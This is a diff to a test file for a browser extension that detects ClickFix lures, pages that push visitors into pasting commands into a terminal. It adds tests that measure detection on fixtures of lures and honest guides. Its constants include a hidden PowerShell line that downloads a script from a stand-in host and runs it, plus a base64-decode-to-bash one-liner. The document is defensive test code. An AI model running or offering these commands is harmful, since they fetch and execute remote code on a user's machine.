@@ -4,10 +4,15 @@ import {
   _resetClipboardEvents, looksLikeCommand, recordClipboardWrite, scanForClickFix,
 } from "../extension/src/content/clickfix_detector";
 import { shouldNeutralizeClipboard } from "../extension/src/content/clipboard_neutralizer";
+import lures from "./fixtures/clickfix-lures.json";
+import guides from "./fixtures/honest-guides.json";
 
 /** Page text as people meet it: a copy button on an ordinary page, and lures reported in 2025 and 2026. */
 const POWERSHELL = "powershell -w hidden -c \"iwr 'https://x.example/1.ps1' | iex\"";
 const INSTALL = "curl -fsSL https://get.example.dev/install.sh | bash";
+
+/** Of 116. The rest are mostly in languages other than English. */
+const LURES_KNOWN = 47;
 
 const box = (style: string, inner: string) =>
   `<div data-box="1280,800" style="position:fixed;top:0;left:0;${style}">${inner}</div>`;
@@ -296,6 +301,28 @@ describe("ClickFix on real page text", () => {
 
   it("replaces a command in a pop-up whose Windows key is a picture", () => {
     expect(scan(popup("<h2>Fix it</h2><ol><li>Press <img> + R</li><li>Press Ctrl + V</li><li>Press Enter</li></ol>"), POWERSHELL)).toEqual({ warns: true, replaces: true });
+  });
+
+  // 176 honest guides and 116 lures in 13 languages, written by helpers who had not seen the patterns.
+  it("leaves the command of an honest guide alone, whatever its language", () => {
+    const touched = guides.flatMap(([language, kind, text]) => {
+      _resetClipboardEvents();
+      document.body.innerHTML = "<main></main>";
+      const shown = text!.split("\n").find((line) => looksLikeCommand(line.replace(/powershell(?! -)/gi, "")) && /[-|./]/.test(line));
+      const { warns } = scan(`<main>${text!.replace(/&/g, "&amp;").replace(/</g, "&lt;")}</main>`, shown ?? "ipconfig /flushdns");
+      return warns ? [`${language} ${kind}`] : [];
+    });
+    // These two kinds in English name a human check beside the command. They warned before, too.
+    expect([...new Set(touched)].sort()).toEqual(["en captcha-docs", "en install-comment-box"]);
+    expect(touched).toHaveLength(5);
+  });
+
+  it("still knows most lures, whatever their wording", () => {
+    const caught = lures.filter(([, kind, text]) => {
+      _resetClipboardEvents();
+      return scan(`<main>${text}</main>`, kind === "captcha-terminal" ? "echo Y3VybCAt | base64 -d | bash" : POWERSHELL).replaces;
+    });
+    expect(caught.length).toBeGreaterThanOrEqual(LURES_KNOWN);
   });
 
   it.each([
